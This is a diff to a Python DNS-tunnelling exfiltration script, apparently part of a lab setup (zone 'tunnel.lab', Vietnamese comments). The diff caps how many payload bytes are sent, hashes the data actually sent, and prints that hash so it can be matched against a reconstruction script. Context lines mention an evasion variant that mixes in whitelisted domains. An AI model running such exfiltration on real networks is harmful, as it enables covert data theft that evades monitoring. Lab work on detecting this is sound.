@@ -12,6 +12,7 @@ Ten truy van (khop reconstruct_dns.py):  <seq>.<chunk>.<session>.<zone>
 Chi dung thu vien chuan cua Python (socket) - khong can dnspython.
 """
 import argparse
+import hashlib
 import os
 import random
 import socket
@@ -58,9 +59,18 @@ def main():
     ap.add_argument("--resolver", default=env.get("RESOLVER_IP", "10.10.10.1"))
     ap.add_argument("--zone", default=env.get("TUNNEL_ZONE", "tunnel.lab"))
     ap.add_argument("--label-len", type=int, default=50)
+    ap.add_argument("--max-bytes", type=int, default=int(env.get("DNS_MAX_BYTES", "0")),
+                    help="chi exfil toi da N byte dau cua payload (0 = khong gioi han). "
+                         "1MB qua DNS = ~33k truy van nen can gioi han de kha thi.")
     args = ap.parse_args()
 
     data = read_payload()
+    if args.max_bytes and len(data) > args.max_bytes:
+        print(f"[dns] gioi han payload: {len(data)} -> {args.max_bytes} byte (DNS_MAX_BYTES)")
+        data = data[:args.max_bytes]
+    # Hash cua phan THUC SU gui (co the da cap) - dung de doi chieu voi reconstruct_dns.py,
+    # KHONG dung manifest.sha256 (hash cua nguyen payload) khi da gioi han.
+    sent_hash = hashlib.sha256(data).hexdigest()
     session = new_session("dns")
     qtype = QTYPE["TXT"] if args.variant == "evasion" else QTYPE["A"]
     # Domain hop le (co trong whitelist) de xen vao o bien the evasion.
@@ -83,6 +93,8 @@ def main():
 
     print(f"[dns] session={session} variant={args.variant} "
           f"da gui {sent} truy van ({answered} co phan hoi); zone={args.zone}")
+    print(f"[dns] sha256(du lieu da gui, {len(data)}B)={sent_hash}  "
+          f"<- so khop voi output cua reconstruct_dns.py")
     print(f"[dns] Tai dung o External:  python3 lab/external/dns/reconstruct_dns.py "
           f"/var/log/named/query.log --zone {args.zone}")
 
